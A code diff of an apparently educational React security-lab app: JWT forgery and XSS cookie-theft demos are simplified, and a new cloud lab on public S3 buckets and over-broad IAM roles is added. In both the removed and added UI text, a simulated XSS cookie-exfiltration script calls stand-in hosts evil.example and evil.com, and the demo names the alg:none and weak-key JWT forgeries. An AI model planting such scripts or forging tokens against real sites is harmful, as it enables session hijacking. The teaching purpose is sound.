-          <div className="flex items-center gap-2 text-xs">
-            {progress.module4BlockedJwtTamper ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
-            ) : (
-              <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
-            )}
-            <span className={progress.module4BlockedJwtTamper ? 'text-slate-200' : 'text-slate-400'}>
-              Block forged admin JWT (alg:none or weak key)
-            </span>
-          </div>
-          <div className="flex items-center gap-2 text-xs">
-            {progress.module4BlockedSessionTheft ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
-            ) : (
-              <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
-            )}
-            <span className={progress.module4BlockedSessionTheft ? 'text-slate-200' : 'text-slate-400'}>
-              Block XSS cookie theft or refresh token reuse
-            </span>
-          </div>
+      {/* INTERACTIVE SVG JWT & COOKIE DIAGRAM */}
+      <div className="bg-slate-900 border border-slate-800 rounded-2xl p-4">
+        <div className="text-[11px] font-mono uppercase tracking-wider text-slate-400 mb-2">
+          JWT Anatomy &amp; HttpOnly Cookie Vault
         </div>
+        <svg viewBox="0 0 860 170" className="w-full h-auto max-h-44 select-none">
+          {/* Left: 3-Part JWT */}
+          <rect x="20" y="20" width="420" height="130" rx="12" fill="#0f172a" stroke="#38bdf8" strokeWidth="1.5" />
+          <text x="230" y="44" textAnchor="middle" fill="#7dd3fc" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            JSON Web Token (3 Base64 Parts)
+          </text>
+
+          <rect x="35" y="58" width="115" height="45" rx="8" fill="#23101c" stroke="#f43f5e" strokeWidth="1.2" />
+          <text x="92" y="78" textAnchor="middle" fill="#fda4af" fontSize="10" fontWeight="bold" fontFamily="monospace">
+            1. HEADER
+          </text>
+          <text x="92" y="93" textAnchor="middle" fill="#fecdd3" fontSize="9" fontFamily="monospace">
+            {verifyJwtSignature ? 'alg: RS256' : 'alg: none'}
+          </text>
+
+          <rect x="162" y="58" width="135" height="45" rx="8" fill="#1e1633" stroke="#a855f7" strokeWidth="1.2" />
+          <text x="229" y="78" textAnchor="middle" fill="#d8b4fe" fontSize="10" fontWeight="bold" fontFamily="monospace">
+            2. PAYLOAD
+          </text>
+          <text x="229" y="93" textAnchor="middle" fill="#e9d5ff" fontSize="9" fontFamily="monospace">
+            role: "admin" (forged)
+          </text>
+
+          <rect
+            x="309"
+            y="58"
+            width="116"
+            height="45"
+            rx="8"
+            fill={verifyJwtSignature ? '#06281e' : '#1e293b'}
+            stroke={verifyJwtSignature ? '#10b981' : '#64748b'}
+            strokeWidth="1.2"
+          />
+          <text x="367" y="78" textAnchor="middle" fill="#6ee7b7" fontSize="10" fontWeight="bold" fontFamily="monospace">
+            3. SIGNATURE
+          </text>
+          <text x="367" y="93" textAnchor="middle" fill="#a7f3d0" fontSize="9" fontFamily="monospace">
+            {verifyJwtSignature ? 'Verified ✓' : 'Ignored!'}
+          </text>
+
+          <text x="230" y="132" textAnchor="middle" fill="#94a3b8" fontSize="10" fontFamily="monospace">
+            {verifyJwtSignature
+              ? 'Server checks signature -> Rejects tampered role="admin"'
+              : 'Without signature check -> Anyone can edit role to "admin"'}
+          </text>
+
+          {/* Right: Cookie Vault vs XSS */}
+          <rect
+            x="470"
+            y="20"
+            width="370"
+            height="130"
+            rx="12"
+            fill={httpOnlyCookie ? '#06281e' : '#23101c'}
+            stroke={httpOnlyCookie ? '#10b981' : '#f43f5e'}
+            strokeWidth="1.5"
+          />
+          <text x="655" y="46" textAnchor="middle" fill="#ffffff" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            Browser Session Cookie Storage
+          </text>
+          <text x="655" y="75" textAnchor="middle" fill="#cbd5e1" fontSize="11" fontFamily="monospace">
+            XSS Script: document.cookie
+          </text>
+          <text
+            x="655"
+            y="105"
+            textAnchor="middle"
+            fill={httpOnlyCookie ? '#34d399' : '#fda4af'}
+            fontSize="11"
+            fontWeight="bold"
+            fontFamily="monospace"
+          >
+            {httpOnlyCookie
+              ? 'LOCKED (HttpOnly) -> Returns "" (Safe!)'
+              : 'EXPOSED (localStorage) -> Token Stolen!'}
+          </text>
+        </svg>
       </div>
 
-      {/* SECTION 1: INTERACTIVE JWT INSPECTOR & TAMPERING LAB */}
-      <div className="bg-slate-900 border border-slate-800 rounded-xl p-5 space-y-5">
-        <div className="flex flex-col sm:flex-row sm:items-center justify-between gap-3 border-b border-slate-800 pb-3">
-          <div>
-            <h3 className="text-sm sm:text-base font-bold text-white flex items-center gap-2">
+      {/* TWO SIMPLE CARDS */}
+      <div className="grid grid-cols-1 md:grid-cols-2 gap-6">
+        {/* Card A: JWT Tampering */}
+        <div className="bg-slate-900 border border-slate-800 rounded-2xl p-5 space-y-4">
+          <div className="flex items-center justify-between">
+            <h3 className="font-bold text-base text-white flex items-center gap-2">
               <Key className="w-4 h-4 text-cyan-400" />
-              1. Interactive JWT Token Inspector &amp; Tampering Lab
+              Part A: JWT Privilege Escalation
             </h3>
-            <p className="text-xs text-slate-400 mt-0.5">
-              Modify JWT header/payload claims to escalate privileges from <code className="text-cyan-300">student</code> to <code className="text-rose-300">admin</code>, then toggle server verification controls.
-            </p>
-          </div>
-
-          <div className="flex items-center bg-slate-950 p-1 rounded-lg border border-slate-800 text-xs font-mono">
             <button
               onClick={() => {
-                setJwtAttackMode('none_alg');
-                setJwtVerdict(null);
+                setVerifyJwtSignature(!verifyJwtSignature);
+                setJwtStatus('idle');
               }}
-              className={`px-3 py-1.5 rounded-md transition-colors ${
-                jwtAttackMode === 'none_alg'
-                  ? 'bg-amber-500/20 text-amber-300 border border-amber-500/40'
-                  : 'text-slate-400 hover:text-slate-200'
+              className={`px-3 py-1 rounded-lg font-mono text-xs font-bold ${
+                verifyJwtSignature
+                  ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
+                  : 'bg-rose-500/20 text-rose-300 border border-rose-500/40'
               }`}
             >
-              Attack A: alg: &quot;none&quot;
-            </button>
-            <button
-              onClick={() => {
-                setJwtAttackMode('weak_secret');
-                setJwtVerdict(null);
-              }}
-              className={`px-3 py-1.5 rounded-md transition-colors ${
-                jwtAttackMode === 'weak_secret'
-                  ? 'bg-amber-500/20 text-amber-300 border border-amber-500/40'
-                  : 'text-slate-400 hover:text-slate-200'
-              }`}
-            >
-              Attack B: Weak HMAC Secret
-            </button>
-          </div>
-        </div>
-
-        <div className="grid grid-cols-1 lg:grid-cols-12 gap-5">
-          {/* Decoded JWT Parts */}
-          <div className="lg:col-span-7 space-y-3">
-            <div className="bg-slate-950 border border-slate-800 rounded-lg p-3 font-mono text-[11px] break-all leading-relaxed">
-              <div className="text-[10px] uppercase tracking-wider text-slate-500 mb-1">
-                Encoded Bearer Token (Authorization: Bearer &lt;token&gt;)
-              </div>
-              <span className="text-rose-400">{encodeBase64Url(headerObj)}</span>
-              <span className="text-slate-500">.</span>
-              <span className="text-purple-400">{encodeBase64Url(payloadObj)}</span>
-              <span className="text-slate-500">.</span>
-              <span className="text-cyan-400">
-                {signaturePreview || '<empty_stripped_signature>'}
-              </span>
-            </div>
-
-            <div className="grid grid-cols-1 sm:grid-cols-3 gap-3 font-mono text-xs">
-              <div className="bg-slate-950 border border-rose-500/30 rounded-lg p-3">
-                <div className="text-[10px] uppercase text-rose-400 font-bold mb-1.5">
-                  Header (Algorithm)
-                </div>
-                <pre className="text-rose-200 text-[11px] overflow-x-auto">
-                  {JSON.stringify(headerObj, null, 2)}
-                </pre>
-              </div>
-
-              <div className="bg-slate-950 border border-purple-500/30 rounded-lg p-3">
-                <div className="flex items-center justify-between mb-1.5">
-                  <span className="text-[10px] uppercase text-purple-400 font-bold">
-                    Payload (Claims)
-                  </span>
-                  <button
-                    onClick={() =>
-                      setTamperedRole((r) => (r === 'student' ? 'admin' : 'student'))
-                    }
-                    className="px-1.5 py-0.5 text-[10px] rounded bg-purple-500/20 text-purple-200 border border-purple-500/40 hover:bg-purple-500/30"
-                  >
-                    role: {tamperedRole}
-                  </button>
-                </div>
-                <pre className="text-purple-200 text-[11px] overflow-x-auto">
-                  {JSON.stringify(payloadObj, null, 2)}
-                </pre>
-              </div>
-
-              <div className="bg-slate-950 border border-cyan-500/30 rounded-lg p-3">
-                <div className="text-[10px] uppercase text-cyan-400 font-bold mb-1.5">
-                  Signature Status
-                </div>
-                <div className="text-[11px] text-cyan-200 break-all">
-                  {jwtAttackMode === 'none_alg'
-                    ? 'UNSIGNED (Trailing dot "." with 0 signature bytes)'
-                    : strongSigningKey
-                    ? 'Forged with guessed HMAC key (Mismatch vs RS256)'
-                    : 'Signed with cracked weak key: "secret123"'}
-                </div>
-              </div>
-            </div>
-          </div>
-
-          {/* Server Verification Controls & Verdict */}
-          <div className="lg:col-span-5 bg-slate-950/80 border border-slate-800 rounded-xl p-4 flex flex-col justify-between space-y-4">
-            <div className="space-y-3">
-              <div className="text-xs font-bold uppercase tracking-wider text-slate-300 flex items-center gap-2">
-                <Shield className="w-4 h-4 text-emerald-400" />
-                API Gateway JWT Verification Policy
-              </div>
-
-              <div className="flex items-center justify-between gap-2 bg-slate-900 border border-slate-800 rounded-lg p-2.5">
-                <div>
-                  <div className="text-xs font-semibold text-slate-200">
-                    Strict Algorithm Whitelist
-                  </div>
-                  <div className="text-[11px] text-slate-400">
-                    Rejects <code className="text-amber-300">alg: &quot;none&quot;</code> &amp; algorithm confusion
-                  </div>
-                </div>
-                <button
-                  onClick={() => {
-                    setEnforceAlgWhitelist(!enforceAlgWhitelist);
-                    setJwtVerdict(null);
-                  }}
-                  className={`px-2.5 py-1 rounded font-mono text-xs font-semibold ${
-                    enforceAlgWhitelist
-                      ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
-                      : 'bg-slate-800 text-slate-400 border border-slate-700'
-                  }`}
-                >
-                  {enforceAlgWhitelist ? 'ON' : 'OFF'}
-                </button>
-              </div>
-
-              <div className="flex items-center justify-between gap-2 bg-slate-900 border border-slate-800 rounded-lg p-2.5">
-                <div>
-                  <div className="text-xs font-semibold text-slate-200">
-                    Strong RS256 / 256-bit Key
-                  </div>
-                  <div className="text-[11px] text-slate-400">
-                    Replaces guessable secret with asymmetric keypair
-                  </div>
-                </div>
-                <button
-                  onClick={() => {
-                    setStrongSigningKey(!strongSigningKey);
-                    setJwtVerdict(null);
-                  }}
-                  className={`px-2.5 py-1 rounded font-mono text-xs font-semibold ${
-                    strongSigningKey
-                      ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
-                      : 'bg-slate-800 text-slate-400 border border-slate-700'
-                  }`}
-                >
-                  {strongSigningKey ? 'ON' : 'OFF'}
-                </button>
-              </div>
-            </div>
-
-            <button
-              onClick={testForgedJwt}
-              className="w-full py-2.5 px-4 rounded-lg bg-cyan-500 hover:bg-cyan-400 text-slate-950 font-bold text-xs flex items-center justify-center gap-2 transition-colors"
-            >
-              <Play className="w-3.5 h-3.5 fill-current" />
-              Send Forged JWT to /api/admin/users
-            </button>
-
-            {jwtVerdict && (
-              <div
-                className={`p-3 rounded-lg border text-xs space-y-1 ${
-                  jwtVerdict.compromised
-                    ? 'bg-rose-950/30 border-rose-500/40 text-rose-200'
-                    : 'bg-emerald-950/30 border-emerald-500/40 text-emerald-200'
-                }`}
-              >
-                <div className="font-bold flex items-center gap-1.5">
-                  {jwtVerdict.compromised ? (
-                    <ShieldAlert className="w-4 h-4 text-rose-400 shrink-0" />
-                  ) : (
-                    <ShieldCheck className="w-4 h-4 text-emerald-400 shrink-0" />
-                  )}
-                  <span>{jwtVerdict.title}</span>
-                </div>
-                <p className="text-[11px] opacity-90 leading-relaxed">{jwtVerdict.message}</p>
-              </div>
-            )}
-          </div>
-        </div>
-      </div>
-
-      {/* SECTION 2: XSS COOKIE THEFT & REFRESH TOKEN ROTATION SIMULATOR */}
-      <div className="grid grid-cols-1 lg:grid-cols-12 gap-6">
-        <div className="lg:col-span-7 bg-slate-900 border border-slate-800 rounded-xl p-5 space-y-4">
-          <div className="flex flex-wrap items-center justify-between gap-2 border-b border-slate-800 pb-3">
-            <div>
-              <h3 className="text-sm sm:text-base font-bold text-white flex items-center gap-2">
-                <Cookie className="w-4 h-4 text-amber-400" />
-                2. XSS Cookie Theft &amp; Refresh Token Rotation
-              </h3>
-              <p className="text-xs text-slate-400 mt-0.5">
-                Test how <code className="text-emerald-300">HttpOnly</code> flags stop XSS token theft and how refresh token rotation detects replay attacks.
-              </p>
-            </div>
-            <button
-              onClick={resetSessionLab}
-              className="flex items-center gap-1 px-2.5 py-1 rounded text-[11px] font-mono bg-slate-950 hover:bg-slate-800 text-slate-300 border border-slate-800"
-            >
-              <RotateCcw className="w-3 h-3" />
-              Reset Session
+              {verifyJwtSignature ? 'Signature Check: ON' : 'Signature Check: OFF'}
             </button>
           </div>
 
-          <div className="bg-slate-950 border border-rose-500/30 rounded-lg p-3 font-mono text-[11px] space-y-1">
-            <div className="text-rose-400 flex items-center gap-1.5 font-semibold">
-              <Bug className="w-3.5 h-3.5" />
-              Injected Stored-XSS Exfiltration Probe:
-            </div>
-            <div className="text-slate-300 overflow-x-auto">
-              &lt;script&gt;fetch(&apos;https://evil.example/steal?c=&apos; + encodeURIComponent(document.cookie || localStorage.getItem(&apos;rt&apos;)))&lt;/script&gt;
-            </div>
+          <div className="bg-slate-950 border border-slate-800 rounded-xl p-3 font-mono text-xs text-slate-300">
+            Payload Edited by Attacker:{' '}
+            <span className="text-purple-300">{`{ "user": "alice", "role": "admin" }`}</span>
           </div>
 
-          <div className="grid grid-cols-1 sm:grid-cols-2 gap-3">
-            <div className="bg-slate-950/80 border border-slate-800 rounded-lg p-3 space-y-2">
-              <div className="text-xs font-bold text-slate-200">Cookie Storage Flags</div>
-              <div className="grid grid-cols-2 gap-1.5">
-                <button
-                  onClick={() => setCookieDefenseMode('insecure_storage')}
-                  className={`py-1.5 px-2 rounded text-[11px] font-mono border ${
-                    cookieDefenseMode === 'insecure_storage'
-                      ? 'bg-rose-500/20 text-rose-300 border-rose-500/40'
-                      : 'bg-slate-900 text-slate-400 border-slate-800'
-                  }`}
-                >
-                  localStorage / JS
-                </button>
-                <button
-                  onClick={() => setCookieDefenseMode('httponly_secure')}
-                  className={`py-1.5 px-2 rounded text-[11px] font-mono border ${
-                    cookieDefenseMode === 'httponly_secure'
-                      ? 'bg-emerald-500/20 text-emerald-300 border-emerald-500/40'
-                      : 'bg-slate-900 text-slate-400 border-slate-800'
-                  }`}
-                >
-                  HttpOnly + Strict
-                </button>
-              </div>
-              <div className="text-[11px] text-slate-400">
-                {cookieDefenseMode === 'httponly_secure'
-                  ? 'Set-Cookie: rt=...; HttpOnly; Secure; SameSite=Strict'
-                  : 'Accessible via window.localStorage & document.cookie'}
-              </div>
-            </div>
+          <button
+            onClick={testForgedAdminToken}
+            className="w-full py-2.5 px-4 rounded-xl bg-cyan-500 hover:bg-cyan-400 text-slate-950 font-bold text-xs sm:text-sm"
+          >
+            Send Forged Admin JWT to Server
+          </button>
 
-            <div className="bg-slate-950/80 border border-slate-800 rounded-lg p-3 space-y-2">
-              <div className="flex items-center justify-between">
-                <span className="text-xs font-bold text-slate-200">Refresh Token Rotation</span>
-                <button
-                  onClick={() => setRefreshRotationEnabled(!refreshRotationEnabled)}
-                  className={`px-2.5 py-0.5 rounded font-mono text-xs font-semibold ${
-                    refreshRotationEnabled
-                      ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
-                      : 'bg-slate-800 text-slate-400 border border-slate-700'
-                  }`}
-                >
-                  {refreshRotationEnabled ? 'ENABLED' : 'OFF'}
-                </button>
-              </div>
-              <div className="font-mono text-[11px] text-slate-300">
-                Active Server Gen: <span className="text-cyan-300">#{tokenGeneration}</span> | Status:{' '}
-                <span className={familyRevoked ? 'text-rose-400 font-bold' : 'text-emerald-400'}>
-                  {familyRevoked ? 'REVOKED' : 'ACTIVE'}
-                </span>
-              </div>
-              <div className="text-[11px] text-slate-400">
-                Revokes entire session family if a spent token is replayed.
-              </div>
-            </div>
-          </div>
-
-          <div className="flex flex-wrap gap-2 pt-1">
-            <button
-              onClick={simulateXssPayload}
-              className="px-3.5 py-2 rounded-lg bg-amber-500 hover:bg-amber-400 text-slate-950 font-bold text-xs transition-colors"
-            >
-              1. Execute XSS Cookie Theft
-            </button>
-            <button
-              onClick={simulateLegitimateRefresh}
-              className="px-3.5 py-2 rounded-lg bg-cyan-500/15 hover:bg-cyan-500/25 text-cyan-300 border border-cyan-500/40 font-semibold text-xs transition-colors"
-            >
-              2. Legitimate Client Refresh
-            </button>
-            <button
-              onClick={simulateAttackerReplay}
-              className="px-3.5 py-2 rounded-lg bg-rose-500/20 hover:bg-rose-500/30 text-rose-300 border border-rose-500/40 font-semibold text-xs transition-colors"
-            >
-              3. Attacker Replays Stolen Token
-            </button>
-          </div>
-
-          {sessionVerdict && (
+          {jwtStatus !== 'idle' && (
             <div
-              className={`p-3 rounded-lg border text-xs space-y-1 ${
-                sessionVerdict.compromised
-                  ? 'bg-rose-950/30 border-rose-500/40 text-rose-200'
-                  : 'bg-emerald-950/30 border-emerald-500/40 text-emerald-200'
+              className={`p-3 rounded-xl border text-xs font-medium ${
+                jwtStatus === 'blocked'
+                  ? 'bg-emerald-950/30 border-emerald-500/40 text-emerald-200'
+                  : 'bg-rose-950/30 border-rose-500/40 text-rose-200'
               }`}
             >
-              <div className="font-bold flex items-center gap-1.5">
-                {sessionVerdict.compromised ? (
-                  <ShieldAlert className="w-4 h-4 text-rose-400 shrink-0" />
-                ) : (
-                  <ShieldCheck className="w-4 h-4 text-emerald-400 shrink-0" />
-                )}
-                <span>{sessionVerdict.title}</span>
-              </div>
-              <p className="text-[11px] opacity-90 leading-relaxed">{sessionVerdict.message}</p>
+              {jwtStatus === 'blocked'
+                ? '401 Unauthorized — Server rejected the forged token because the RS256 signature did not match!'
+                : '200 OK — Server trusted role="admin" without verifying the signature!'}
             </div>
           )}
         </div>
 
-        {/* RIGHT: LIVE MODULE 04 SECURITY EVENT LOG */}
-        <div className="lg:col-span-5 bg-slate-900 border border-slate-800 rounded-xl p-5 flex flex-col justify-between space-y-3">
-          <div className="flex items-center justify-between border-b border-slate-800 pb-3">
-            <h3 className="text-sm font-bold text-white flex items-center gap-2">
-              <Terminal className="w-4 h-4 text-cyan-400" />
-              Token &amp; Session Audit Telemetry
+        {/* Card B: XSS Cookie Theft */}
+        <div className="bg-slate-900 border border-slate-800 rounded-2xl p-5 space-y-4">
+          <div className="flex items-center justify-between">
+            <h3 className="font-bold text-base text-white flex items-center gap-2">
+              <Cookie className="w-4 h-4 text-amber-400" />
+              Part B: XSS Session Cookie Theft
             </h3>
             <button
-              onClick={() => setEventLogs([])}
-              className="text-[11px] font-mono text-slate-400 hover:text-slate-200"
+              onClick={() => {
+                setHttpOnlyCookie(!httpOnlyCookie);
+                setCookieStatus('idle');
+              }}
+              className={`px-3 py-1 rounded-lg font-mono text-xs font-bold ${
+                httpOnlyCookie
+                  ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
+                  : 'bg-rose-500/20 text-rose-300 border border-rose-500/40'
+              }`}
             >
-              Clear
+              {httpOnlyCookie ? 'HttpOnly Flag: ON' : 'HttpOnly Flag: OFF'}
             </button>
           </div>
 
-          <div className="bg-slate-950 border border-slate-800 rounded-lg p-3 h-[330px] overflow-y-auto font-mono text-[11px] space-y-2">
-            {eventLogs.length === 0 ? (
-              <div className="text-slate-500 text-center py-12">
-                No session or JWT events recorded yet.
-              </div>
-            ) : (
-              eventLogs.map((ev) => {
-                const style =
-                  ev.severity === 'vulnerable'
-                    ? 'bg-rose-950/30 border-rose-500/30 text-rose-200'
-                    : ev.severity === 'blocked'
-                    ? 'bg-emerald-950/30 border-emerald-500/30 text-emerald-200'
-                    : 'bg-slate-900/80 border-slate-800 text-slate-300';
+          <div className="bg-slate-950 border border-slate-800 rounded-xl p-3 font-mono text-xs text-rose-300">
+            Malicious Script: <span className="text-slate-300">fetch("evil.com?c=" + document.cookie)</span>
+          </div>
 
-                return (
-                  <div key={ev.id} className={`p-2 rounded border space-y-1 ${style}`}>
-                    <div className="flex items-center justify-between text-[10px]">
-                      <span className="text-slate-400">{ev.timestamp}</span>
-                      <span className="font-bold">HTTP {ev.status}</span>
-                    </div>
-                    <div className="text-cyan-300 font-semibold">{ev.endpoint}</div>
-                    <div className="text-[11px] opacity-90">{ev.detail}</div>
-                  </div>
-                );
-              })
+          <button
+            onClick={testXssCookieTheft}
+            className="w-full py-2.5 px-4 rounded-xl bg-amber-500 hover:bg-amber-400 text-slate-950 font-bold text-xs sm:text-sm"
+          >
+            Run XSS Cookie Theft Probe
+          </button>
+
+          {cookieStatus !== 'idle' && (
+            <div
+              className={`p-3 rounded-xl border text-xs font-medium ${
+                cookieStatus === 'blocked'
+                  ? 'bg-emerald-950/30 border-emerald-500/40 text-emerald-200'
+                  : 'bg-rose-950/30 border-rose-500/40 text-rose-200'
+              }`}
+            >
+              {cookieStatus === 'blocked'
+                ? 'Blocked — HttpOnly prevents JavaScript from reading the session cookie!'
+                : 'Stolen — Malicious JavaScript read your token and sent it to evil.com!'}
+            </div>
+          )}
+        </div>
+      </div>
+    </div>
+  );
+}
+
+// ============================================================================
+// LAB 05 (NEW): CLOUD SECURITY (S3 BUCKET & IAM LEAST PRIVILEGE)
+// ============================================================================
+
+function LabFiveCloudSecurity({
+  progress,
+  onMarkProgress
+}: {
+  progress: LabCompletionState;
+  onMarkProgress: (key: keyof LabCompletionState) => void;
+}) {
+  const [bucketPrivate, setBucketPrivate] = useState<boolean>(false);
+  const [bucketTestResult, setBucketTestResult] = useState<'idle' | 'leaked' | 'denied'>('idle');
+
+  const [iamLeastPrivilege, setIamLeastPrivilege] = useState<boolean>(false);
+  const [iamTestResult, setIamTestResult] = useState<'idle' | 'deleted' | 'blocked'>('idle');
+
+  const testPublicBucket = () => {
+    if (bucketPrivate) {
+      setBucketTestResult('denied');
+      onMarkProgress('m5BucketSecured');
+    } else {
+      setBucketTestResult('leaked');
+    }
+  };
+
+  const testIamEscalation = () => {
+    if (iamLeastPrivilege) {
+      setIamTestResult('blocked');
+      onMarkProgress('m5IamHardened');
+    } else {
+      setIamTestResult('deleted');
+    }
+  };
+
+  return (
+    <div className="space-y-6">
+      <LabHeaderCard
+        badge="Lab 05 // Cloud Infrastructure & IAM Defense"
+        title="Cloud Security: Fixing Public S3 Storage & Over-Permissive IAM Roles"
+        subtitle="The #1 cause of cloud data breaches is misconfigured storage buckets and cloud keys with AdministratorAccess (*:*). Lock down both cloud resources below."
+        steps={[
+          'Set S3 Bucket to "Private + Encrypted" and test anonymous access',
+          'Switch Web App IAM Role to "Least Privilege" (read uploads only)',
+          'Test a compromised app key trying to delete the production database'
+        ]}
+        objectives={[
+          { label: 'Block anonymous S3 bucket access (403 Denied)', done: progress.m5BucketSecured },
+          { label: 'Enforce IAM Least Privilege on Cloud DB', done: progress.m5IamHardened }
+        ]}
+      />
+
+      {/* INTERACTIVE SVG CLOUD ARCHITECTURE DIAGRAM */}
+      <div className="bg-slate-900 border border-slate-800 rounded-2xl p-4">
+        <div className="text-[11px] font-mono uppercase tracking-wider text-slate-400 mb-2 flex items-center justify-between">
+          <span>AWS / Cloud VPC Security Posture Diagram</span>
+          <span className={bucketPrivate && iamLeastPrivilege ? 'text-emerald-400' : 'text-rose-400'}>
+            {bucketPrivate && iamLeastPrivilege ? 'CLOUD POSTURE: HARDENED' : 'CLOUD POSTURE: EXPOSED'}
+          </span>
+        </div>
+        <svg viewBox="0 0 860 190" className="w-full h-auto max-h-48 select-none">
+          {/* Cloud Boundary Box */}
+          <rect
+            x="270"
+            y="14"
+            width="570"
+            height="162"
+            rx="16"
+            fill="#0b1324"
+            stroke="#334155"
+            strokeDasharray="6,4"
+            strokeWidth="1.5"
+          />
+          <text x="555" y="34" textAnchor="middle" fill="#64748b" fontSize="11" fontWeight="bold" fontFamily="monospace">
+            CORPORATE CLOUD ACCOUNT (vpc-prod-01)
+          </text>
+
+          {/* Left: Internet / Attacker */}
+          <rect x="20" y="50" width="180" height="90" rx="12" fill="#0f172a" stroke="#f59e0b" strokeWidth="1.5" />
+          <text x="110" y="82" textAnchor="middle" fill="#fcd34d" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            External Scanner
+          </text>
+          <text x="110" y="102" textAnchor="middle" fill="#cbd5e1" fontSize="10" fontFamily="monospace">
+            Anonymous HTTP GET
+          </text>
+          <text x="110" y="118" textAnchor="middle" fill="#94a3b8" fontSize="10" fontFamily="monospace">
+            + Leaked App Key
+          </text>
+
+          {/* Arrows into Cloud */}
+          <line
+            x1="200"
+            y1="75"
+            x2="305"
+            y2="68"
+            stroke={bucketPrivate ? '#10b981' : '#f43f5e'}
+            strokeWidth="2"
+          />
+          <line
+            x1="200"
+            y1="115"
+            x2="305"
+            y2="132"
+            stroke={iamLeastPrivilege ? '#10b981' : '#f43f5e'}
+            strokeWidth="2"
+          />
+
+          {/* Top Cloud Service: S3 Bucket */}
+          <rect
+            x="312"
+            y="44"
+            width="235"
+            height="54"
+            rx="10"
+            fill={bucketPrivate ? '#06281e' : '#23101c'}
+            stroke={bucketPrivate ? '#10b981' : '#f43f5e'}
+            strokeWidth="1.5"
+          />
+          <text x="429" y="66" textAnchor="middle" fill="#ffffff" fontSize="11" fontWeight="bold" fontFamily="monospace">
+            S3: company-backups-2026
+          </text>
+          <text
+            x="429"
+            y="84"
+            textAnchor="middle"
+            fill={bucketPrivate ? '#34d399' : '#fda4af'}
+            fontSize="10"
+            fontFamily="monospace"
+          >
+            {bucketPrivate ? 'PRIVATE + KMS ENCRYPTED' : 'PUBLIC READ (EXPOSED!)'}
+          </text>
+
+          {/* Bottom Cloud Service: IAM Role */}
+          <rect
+            x="312"
+            y="110"
+            width="235"
+            height="54"
+            rx="10"
+            fill={iamLeastPrivilege ? '#06281e' : '#23101c'}
+            stroke={iamLeastPrivilege ? '#10b981' : '#f43f5e'}
+            strokeWidth="1.5"
+          />
+          <text x="429" y="132" textAnchor="middle" fill="#ffffff" fontSize="11" fontWeight="bold" fontFamily="monospace">
+            IAM Role: webapp-service
+          </text>
+          <text
+            x="429"
+            y="150"
+            textAnchor="middle"
+            fill={iamLeastPrivilege ? '#34d399' : '#fda4af'}
+            fontSize="10"
+            fontFamily="monospace"
+          >
+            {iamLeastPrivilege ? 's3:GetObject (/uploads only)' : 'AdministratorAccess (*:*)'}
+          </text>
+
+          {/* Arrow from IAM to Production RDS Database */}
+          <line
+            x1="547"
+            y1="137"
+            x2="625"
+            y2="137"
+            stroke={iamLeastPrivilege ? '#475569' : '#f43f5e'}
+            strokeWidth="2"
+          />
+          <rect
+            x="630"
+            y="88"
+            width="190"
+            height="76"
+            rx="10"
+            fill="#0f172a"
+            stroke={iamLeastPrivilege ? '#10b981' : '#f43f5e'}
+            strokeWidth="1.5"
+          />
+          <text x="725" y="116" textAnchor="middle" fill="#e2e8f0" fontSize="11" fontWeight="bold" fontFamily="monospace">
+            Cloud SQL / RDS DB
+          </text>
+          <text x="725" y="134" textAnchor="middle" fill="#38bdf8" fontSize="10" fontFamily="monospace">
+            prod-customers-db
+          </text>
+          <text
+            x="725"
+            y="150"
+            textAnchor="middle"
+            fill={iamLeastPrivilege ? '#10b981' : '#f43f5e'}
+            fontSize="10"
+            fontWeight="bold"
+            fontFamily="monospace"
+          >
+            {iamLeastPrivilege ? 'ISOLATED & SAFE' : 'AT RISK OF DELETION'}
+          </text>
+        </svg>
+      </div>
+
+      {/* TWO CLOUD LAB CARDS */}
+      <div className="grid grid-cols-1 md:grid-cols-2 gap-6">
+        {/* Scenario A: S3 Bucket */}
+        <div className="bg-slate-900 border border-slate-800 rounded-2xl p-5 space-y-4">
+          <div className="flex items-center justify-between">
+            <h3 className="font-bold text-base text-white flex items-center gap-2">
+              {bucketPrivate ? (
+                <Cloud className="w-4 h-4 text-emerald-400" />
+              ) : (
+                <CloudOff className="w-4 h-4 text-rose-400" />
+              )}
+              1. Cloud Storage Bucket ACL
+            </h3>
+            <button
+              onClick={() => {
+                setBucketPrivate(!bucketPrivate);
+                setBucketTestResult('idle');
+              }}
+              className={`px-3 py-1 rounded-lg font-mono text-xs font-bold ${
+                bucketPrivate
+                  ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
+                  : 'bg-rose-500/20 text-rose-300 border border-rose-500/40'
+              }`}
+            >
+              {bucketPrivate ? 'Private + Encrypted' : 'Public Read (Unsafe)'}
+            </button>
+          </div>
+
+          <p className="text-xs text-slate-400">
+            Bucket <code className="text-cyan-300">s3://company-backups-2026</code> stores database snapshots and customer CSV exports.
+          </p>
+
+          <button
+            onClick={testPublicBucket}
+            className="w-full py-2.5 px-4 rounded-xl bg-cyan-500 hover:bg-cyan-400 text-slate-950 font-bold text-xs sm:text-sm"
+          >
+            Test Anonymous Cloud Bucket Access
+          </button>
+
+          {bucketTestResult !== 'idle' && (
+            <div
+              className={`p-3 rounded-xl border text-xs space-y-1 ${
+                bucketTestResult === 'denied'
+                  ? 'bg-emerald-950/30 border-emerald-500/40 text-emerald-200'
+                  : 'bg-rose-950/30 border-rose-500/40 text-rose-200'
+              }`}
+            >
+              <div className="font-bold">
+                {bucketTestResult === 'denied'
+                  ? 'HTTP 403 AccessDenied — Bucket Secured!'
+                  : 'HTTP 200 OK — Data Breach! Files Listed Publicly:'}
+              </div>
+              {bucketTestResult === 'leaked' && (
+                <div className="font-mono text-[11px] text-rose-300">
+                  • customers_2026.csv (42 MB) • prod_db_dump.sql
+                </div>
+              )}
+            </div>
+          )}
+        </div>
+
+        {/* Scenario B: IAM Least Privilege */}
+        <div className="bg-slate-900 border border-slate-800 rounded-2xl p-5 space-y-4">
+          <div className="flex items-center justify-between">
